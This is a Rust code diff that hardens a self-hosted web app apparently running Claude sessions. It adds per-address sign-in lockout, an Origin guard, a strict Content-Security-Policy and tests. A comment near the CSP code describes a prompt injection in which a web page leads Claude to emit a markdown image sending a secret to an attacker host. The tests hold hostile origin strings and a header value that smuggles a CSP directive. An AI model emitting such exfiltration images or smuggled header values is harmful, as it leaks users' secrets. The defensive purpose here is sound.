@@ -35,15 +35,111 @@ pub struct Web {
     pub app: Shared,
     pub token: Arc<String>,
     pub push: Arc<Push>,
-    /// Recent failed sign-ins, from anywhere.
-    pub failures: Arc<std::sync::Mutex<Vec<std::time::Instant>>>,
+    /// Recent failed sign-ins, by client address.
+    pub failures: Arc<std::sync::Mutex<Failures>>,
 }
 
-/// Failed sign-ins allowed in `LOCK_WINDOW` before sign-in is refused for
-/// everyone until the window has passed. The token is 192 random bits, so
-/// this only stops noise; it never locks out a session that is signed in.
+/// Failed sign-ins allowed from one address in `LOCK_WINDOW` before sign-in
+/// is refused to that address until the window has passed. Counted per
+/// address, not for everyone: a global count let anyone keep the owner from
+/// signing in on a new device. The token is 192 random bits, so this only
+/// stops noise; it never locks out a session that is signed in.
 const MAX_FAILURES: usize = 10;
 const LOCK_WINDOW: Duration = Duration::from_secs(15 * 60);
+/// Addresses remembered at most (forged headers on a direct connection could
+/// make up new ones); past this, the oldest are dropped.
+const MAX_TRACKED: usize = 10_000;
+
+#[derive(Default)]
+pub struct Failures(std::collections::HashMap<String, Vec<std::time::Instant>>);
+
+impl Failures {
+    fn prune(&mut self) {
+        self.0.retain(|_, v| {
+            v.retain(|t| t.elapsed() < LOCK_WINDOW);
+            !v.is_empty()
+        });
+    }
+
+    fn locked(&mut self, who: &str) -> bool {
+        self.prune();
+        self.0.get(who).is_some_and(|v| v.len() >= MAX_FAILURES)
+    }
+
+    fn fail(&mut self, who: &str) {
+        if self.0.len() >= MAX_TRACKED && !self.0.contains_key(who) {
+            self.prune();
+            if self.0.len() >= MAX_TRACKED {
+                let oldest = self.0.iter().min_by_key(|(_, v)| v.last().copied()).map(|(k, _)| k.clone());
+                if let Some(k) = oldest {
+                    self.0.remove(&k);
+                }
+            }
+        }
+        self.0.entry(who.to_string()).or_default().push(std::time::Instant::now());
+    }
+}
+
+/// Extra origins the web app may be used from (`AWAK_ORIGINS`, comma
+/// separated, e.g. `https://awak.example.com`), for a proxy that does not
+/// pass the visitor's Host on. Normally none are needed: the page's own
+/// host is always allowed.
+fn extra_origins() -> &'static [String] {
+    static O: std::sync::OnceLock<Vec<String>> = std::sync::OnceLock::new();
+    O.get_or_init(|| {
+        std::env::var("AWAK_ORIGINS")
+            .unwrap_or_default()
+            .split(',')
+            .map(|s| s.trim().trim_end_matches('/').to_ascii_lowercase())
+            .filter(|s| !s.is_empty())
+            .collect()
+    })
+}
+
+/// Whether a browser request from `origin` may use this server. The cookie
+/// is `SameSite=Strict`, but "site" means the registrable domain: every
+/// other `*.ployin.dev` site (anyone can publish one) is the same site and
+/// its pages get the cookie sent along, on websockets and on plain POSTs
+/// alike. So the origin itself must be this server's: its host is the
+/// request's Host (or the proxy's X-Forwarded-Host), with https behind an
+/// https proxy, or it is listed in `extra`.
+pub fn origin_allowed(origin: &str, host: Option<&str>, forwarded_host: Option<&str>, https: bool, extra: &[String]) -> bool {
+    let origin = origin.trim().trim_end_matches('/').to_ascii_lowercase();
+    if extra.iter().any(|e| *e == origin) {
+        return true;
+    }
+    let Some((scheme, authority)) = origin.split_once("://") else { return false };
+    if https && scheme != "https" {
+        return false;
+    }
+    if !matches!(scheme, "https" | "http") || authority.is_empty() {
+        return false;
+    }
+    [host, forwarded_host].into_iter().flatten().any(|h| h.trim().eq_ignore_ascii_case(authority))
+}
+
+/// Refuses requests a browser sends from a page of another origin (see
+/// `origin_allowed`). Requests without an Origin (curl, scripts, a plain
+/// navigation) go on; the API still needs the token.
+async fn origin_guard(req: Request, next: Next) -> Response {
+    let h = req.headers();
+    if let Some(origin) = h.get(header::ORIGIN) {
+        let host = h.get(header::HOST).and_then(|v| v.to_str().ok()).map(str::to_string).or_else(|| req.uri().authority().map(|a| a.to_string()));
+        let fwd = h.get("x-forwarded-host").and_then(|v| v.to_str().ok());
+        let ok = origin.to_str().is_ok_and(|o| origin_allowed(o, host.as_deref(), fwd, is_https(h), extra_origins()));
+        if !ok {
+            tracing::warn!(
+                "refused {} {} from origin {:?} (host {:?}); set AWAK_ORIGINS if this is your own address",
+                req.method(),
+                req.uri().path(),
+                origin,
+                host.unwrap_or_default()
+            );
+            return (StatusCode::FORBIDDEN, "requests from other sites are not allowed").into_response();
+        }
+    }
+    next.run(req).await
+}
 
 type Res<T> = Result<T, (StatusCode, String)>;
 
@@ -143,6 +239,7 @@ pub fn router(web: Web) -> Router {
         .route("/download/awak.apk", get(android_apk))
         .merge(api)
         .fallback(assets)
+        .layer(middleware::from_fn(origin_guard))
         .layer(middleware::from_fn(security_headers))
         .with_state(web)
 }
@@ -168,15 +265,41 @@ async fn android_apk(State(web): State<Web>) -> Response {
     }
 }
 
+/// The Content-Security-Policy: scripts, data and pictures only from awak
+/// itself. Pictures from elsewhere matter most: a chat shows what Claude
+/// writes, and Claude may have read a page that told it to write
+/// `![](https://attacker/?secret)`; the browser would fetch that by itself.
+/// Styles may be inline (Svelte's `style=` and xterm.js need it). `host`
+/// adds this server's websocket address for browsers whose 'self' does not
+/// cover ws:/wss: (older Safari).
+pub fn csp(host: Option<&str>) -> String {
+    let host = host.filter(|h| !h.is_empty() && h.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | ':' | '[' | ']')));
+    let ws = host.map(|h| format!(" wss://{h} ws://{h}")).unwrap_or_default();
+    format!(
+        "default-src 'self'; script-src 'self'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; \
+         font-src 'self' data:; connect-src 'self'{ws}; worker-src 'self'; manifest-src 'self'; object-src 'none'; \
+         base-uri 'none'; form-action 'self'; frame-ancestors 'none'"
+    )
+}
+
 /// awak can be reached from the internet (behind a proxy), so: no framing by
-/// other sites, no MIME sniffing, no referrer, and API answers never cached.
+/// other sites, no MIME sniffing, no referrer, a strict CSP, HTTPS only once
+/// seen over HTTPS, and API answers never cached.
 async fn security_headers(req: Request, next: Next) -> Response {
     let api = req.uri().path().starts_with("/api/");
+    let https = is_https(req.headers());
+    let host = req.headers().get(header::HOST).and_then(|v| v.to_str().ok()).map(str::to_string);
     let mut res = next.run(req).await;
     let h = res.headers_mut();
     h.insert(header::X_FRAME_OPTIONS, header::HeaderValue::from_static("DENY"));
     h.insert(header::X_CONTENT_TYPE_OPTIONS, header::HeaderValue::from_static("nosniff"));
     h.insert(header::REFERRER_POLICY, header::HeaderValue::from_static("no-referrer"));
+    if let Ok(v) = header::HeaderValue::from_str(&csp(host.as_deref())) {
+        h.insert(header::CONTENT_SECURITY_POLICY, v);
+    }
+    if https {
+        h.insert(header::STRICT_TRANSPORT_SECURITY, header::HeaderValue::from_static("max-age=31536000"));
+    }
     if api {
         h.insert(header::CACHE_CONTROL, header::HeaderValue::from_static("no-store, private"));
     }
@@ -225,17 +348,13 @@ fn is_https(headers: &HeaderMap) -> bool {
 }
 
 async fn login(State(web): State<Web>, headers: HeaderMap, Json(b): Json<LoginBody>) -> Response {
-    let locked = {
-        let mut f = web.failures.lock().unwrap();
-        f.retain(|t| t.elapsed() < LOCK_WINDOW);
-        f.len() >= MAX_FAILURES
-    };
-    if locked {
+    let who = client_ip(&headers);
+    if web.failures.lock().unwrap().locked(&who) {
         return (StatusCode::TOO_MANY_REQUESTS, "Too many wrong tokens. Sign-in is paused for 15 minutes.").into_response();
     }
     if !same(b.token.trim(), &web.token) {
-        web.failures.lock().unwrap().push(std::time::Instant::now());
-        tracing::warn!("failed sign-in from {}", client_ip(&headers));
+        web.failures.lock().unwrap().fail(&who);
+        tracing::warn!("failed sign-in from {who}");
         // Slows down guessing.
         tokio::time::sleep(Duration::from_millis(800)).await;
         return (StatusCode::UNAUTHORIZED, "That token was not accepted.").into_response();
@@ -248,6 +367,9 @@ fn client_ip(headers: &HeaderMap) -> String {
     ["cf-connecting-ip", "x-forwarded-for"]
         .iter()
         .find_map(|k| headers.get(*k).and_then(|v| v.to_str().ok()))
+        .and_then(|v| v.split(',').next())
+        .map(str::trim)
+        .filter(|v| !v.is_empty())
         .unwrap_or("a direct connection")
         .to_string()
 }
@@ -999,4 +1121,83 @@ async fn term_loop(app: Shared, id: String, socket: WebSocket) {
     // Detaching leaves Claude running in tmux.
     let _ = child.kill();
     send_task.abort();
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    const HOST: Option<&str> = Some("awak-app.ployin.dev");
+
+    #[test]
+    fn own_origin_is_allowed() {
+        assert!(origin_allowed("https://awak-app.ployin.dev", HOST, None, true, &[]));
+        assert!(origin_allowed("https://AWAK-APP.ployin.dev/", HOST, None, true, &[]));
+        // Straight to the server on the tailnet: plain http, host with port.
+        assert!(origin_allowed("http://100.64.0.7:3300", Some("100.64.0.7:3300"), None, false, &[]));
+        assert!(origin_allowed("https://awak-app.ployin.dev", Some("127.0.0.1:3300"), HOST, true, &[]));
+    }
+
+    #[test]
+    fn other_sites_are_refused() {
+        // Same site (cookie is sent), other origin: the attack this stops.
+        assert!(!origin_allowed("https://evil.ployin.dev", HOST, None, true, &[]));
+        assert!(!origin_allowed("https://awak-app.ployin.dev.evil.example", HOST, None, true, &[]));
+        assert!(!origin_allowed("https://ployin.dev", HOST, None, true, &[]));
+        assert!(!origin_allowed("null", HOST, None, true, &[]));
+        assert!(!origin_allowed("", HOST, None, true, &[]));
+        assert!(!origin_allowed("https://awak-app.ployin.dev", None, None, true, &[]));
+        // http page of the same host behind an https proxy.
+        assert!(!origin_allowed("http://awak-app.ployin.dev", HOST, None, true, &[]));
+        assert!(!origin_allowed("ftp://awak-app.ployin.dev", HOST, None, false, &[]));
+    }
+
+    #[test]
+    fn listed_origins_are_allowed() {
+        let extra = vec!["https://awak.example.com".to_string()];
+        assert!(origin_allowed("https://awak.example.com/", Some("127.0.0.1:3300"), None, true, &extra));
+        assert!(!origin_allowed("https://other.example.com", Some("127.0.0.1:3300"), None, true, &extra));
+    }
+
+    #[test]
+    fn lockout_is_per_address() {
+        let mut f = Failures::default();
+        for _ in 0..MAX_FAILURES {
+            assert!(!f.locked("203.0.113.9"));
+            f.fail("203.0.113.9");
+        }
+        assert!(f.locked("203.0.113.9"));
+        // Someone else's wrong tokens do not keep the owner out.
+        assert!(!f.locked("198.51.100.7"));
+    }
+
+    #[test]
+    fn tracked_addresses_are_bounded() {
+        let mut f = Failures::default();
+        for i in 0..MAX_TRACKED + 50 {
+            f.fail(&format!("10.0.{}.{}", i / 256, i % 256));
+        }
+        assert!(f.0.len() <= MAX_TRACKED);
+    }
+
+    #[test]
+    fn client_ip_takes_the_first_address() {
+        let mut h = HeaderMap::new();
+        assert_eq!(client_ip(&h), "a direct connection");
+        h.insert("x-forwarded-for", "203.0.113.9, 10.0.0.1".parse().unwrap());
+        assert_eq!(client_ip(&h), "203.0.113.9");
+        h.insert("cf-connecting-ip", "198.51.100.7".parse().unwrap());
+        assert_eq!(client_ip(&h), "198.51.100.7");
+    }
+
+    #[test]
+    fn csp_allows_only_this_server() {
+        let c = csp(HOST);
+        assert!(c.contains("img-src 'self' data: blob:;"));
+        assert!(c.contains("connect-src 'self' wss://awak-app.ployin.dev ws://awak-app.ployin.dev;"));
+        assert!(c.contains("frame-ancestors 'none'"));
+        // A Host that could add directives is left out.
+        assert!(csp(Some("x; script-src *")).contains("connect-src 'self';"));
+        assert!(csp(None).contains("connect-src 'self';"));
+    }
 }
